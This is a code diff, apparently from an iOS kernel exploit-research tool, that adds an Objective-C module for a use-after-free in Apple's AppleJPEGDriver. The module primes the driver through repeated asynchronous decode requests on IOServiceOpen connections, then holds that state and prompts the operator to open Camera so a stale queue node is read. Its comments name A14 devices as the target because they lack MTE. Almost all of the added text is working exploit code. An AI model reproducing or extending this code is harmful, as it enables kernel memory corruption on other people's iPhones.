@@ -3064,6 +3064,108 @@ NSString *ModScalerOpProbe(void) {
     return out;
 }
 
+// ---- prime the driver and HOLD the state for the Camera trigger ------------
+// The public PoC's panic is deferred: the app primes the driver with async
+// decodes and closes its connections, and then Camera performs its own SYNC
+// decode, which waits 10 s, times out, and frees a request WITHOUT dequeuing
+// its queue node.  A later HW completion walks the stale queue and reads
+// *(node + 8).  On the A14 there is no MTE, so that read succeeds instead of
+// faulting - which is what makes this device the target.
+//
+// An app cannot open Camera itself, so this module does the priming and then
+// HOLDS the driver in that state, logging a marker so the operator knows when
+// to open Camera.  Everything goes to Documents/jpeguaf.log, because a panic
+// kills the streamed stdout but not the file.
+NSString *ModJPEGCameraPrime(void) {
+    NSMutableString *out = [NSMutableString string];
+    [@"" writeToFile:jpegUAFFile() atomically:YES
+             encoding:NSUTF8StringEncoding error:nil];
+
+    io_service_t svc = IOServiceGetMatchingService(kIOMainPortDefault,
+                        IOServiceNameMatching("AppleJPEGDriver"));
+    if (!svc) svc = IOServiceGetMatchingService(kIOMainPortDefault,
+                        IOServiceMatching("AppleJPEGDriver"));
+    if (!svc) { [out appendString:@"AppleJPEGDriver: service not found\n"]; return out; }
+
+    const uint32_t W = 2048, H = 2048;
+    UIGraphicsBeginImageContext(CGSizeMake(W, H));
+    [[UIColor redColor] setFill];
+    UIRectFill(CGRectMake(0, 0, W, H));
+    UIImage *im = UIGraphicsGetImageFromCurrentImageContext();
+    UIGraphicsEndImageContext();
+    NSData *jpeg = UIImageJPEGRepresentation(im, 0.9);
+    if (!jpeg) { [out appendString:@"JPEG generation failed\n"]; IOObjectRelease(svc); return out; }
+    IOSurfaceRef src = jpegMakeSrc(jpeg), dst = jpegMakeDst(W, H);
+    if (!src || !dst) {
+        [out appendString:@"surface creation failed\n"];
+        if (src) CFRelease(src);
+        if (dst) CFRelease(dst);
+        IOObjectRelease(svc);
+        return out;
+    }
+    uint32_t sID = IOSurfaceGetID(src), dID = IOSurfaceGetID(dst);
+    NSString *hdr = [NSString stringWithFormat:@"src=%u dst=%u jpeg=%lu B",
+                     sID, dID, (unsigned long)jpeg.length];
+    jpegUAFFlog(hdr); [out appendFormat:@"%@\n", hdr];
+
+    // ---- phase 1: prime with async decodes, then close -------------------
+    int victim = 0, reclaim = 0;
+    for (int cyc = 0; cyc < 60; cyc++) {
+        io_connect_t v = 0;
+        if (IOServiceOpen(svc, mach_task_self(), 0, &v) == KERN_SUCCESS && v) {
+            for (int j = 0; j < 5; j++)
+                if (jpegAsyncDecode(v, sID, dID, W, H, 0x4141 + j) == KERN_SUCCESS)
+                    victim++;
+            IOServiceClose(v);
+        }
+        for (int r = 0; r < 3; r++) {
+            io_connect_t rc = 0;
+            if (IOServiceOpen(svc, mach_task_self(), 0, &rc) == KERN_SUCCESS && rc) {
+                for (int j = 0; j < 3; j++)
+                    if (jpegAsyncDecode(rc, sID, dID, W, H, 0xBEEF + j) == KERN_SUCCESS)
+                        reclaim++;
+                IOServiceClose(rc);
+            }
+        }
+    }
+    NSString *p1 = [NSString stringWithFormat:
+                    @"phase 1 primed: victim=%d reclaim=%d", victim, reclaim];
+    jpegUAFFlog(p1); [out appendFormat:@"%@\n", p1];
+
+    // ---- phase 2: HOLD the state, keep pressure, wait for Camera ---------
+    jpegUAFFlog(@">>> HOLDING - OPEN CAMERA NOW <<<");
+    [out appendString:@">>> HOLDING - OPEN CAMERA NOW <<<\n"];
+    int held = 0;
+    for (int i = 0; i < 240; i++) {           // ~2 minutes of holding
+        io_connect_t hc = 0;
+        if (IOServiceOpen(svc, mach_task_self(), 0, &hc) == KERN_SUCCESS && hc) {
+            for (int j = 0; j < 3; j++)
+                if (jpegAsyncDecode(hc, sID, dID, W, H, 0xC0DE + j) == KERN_SUCCESS)
+                    held++;
+            IOServiceClose(hc);
+        }
+        if ((i + 1) % 40 == 0) {
+            NSString *l = [NSString stringWithFormat:@"holding: %d held, +%ds",
+                           held, (i + 1) / 20];
+            jpegUAFFlog(l); [out appendFormat:@"%@\n", l];
+        }
+        usleep(50000);
+    }
+    jpegUAFFlog(@"hold window closed");
+    [out appendString:@"hold window closed\n"];
+
+    BOOL healthy = jpegHealth(svc);
+    NSString *res = [NSString stringWithFormat:
+        @"done: victim=%d reclaim=%d held=%d driver %@", victim, reclaim, held,
+        healthy ? @"OK" : @"BROKEN"];
+    jpegUAFFlog(res); [out appendFormat:@"%@\n", res];
+    [out appendFormat:@"log: %@\n", jpegUAFFile()];
+
+    IOObjectRelease(svc);
+    CFRelease(src); CFRelease(dst);
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -3121,6 +3223,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"jpeg uaf5"])          return ModJPEGUAF5();
     if ([name hasPrefix:@"scaler uaf"])        return ModScalerUAF();
     if ([name hasPrefix:@"scaler op"])         return ModScalerOpProbe();
+    if ([name hasPrefix:@"camera prime"])       return ModJPEGCameraPrime();
     if ([name hasPrefix:@"jpeg uaf"])           return ModJPEGUAF();
     if ([name hasPrefix:@"jpeg sync"])          return ModJPEGSyncProbe();
     if ([name hasPrefix:@"jpeg stall"])         return ModJPEGStallHunt();
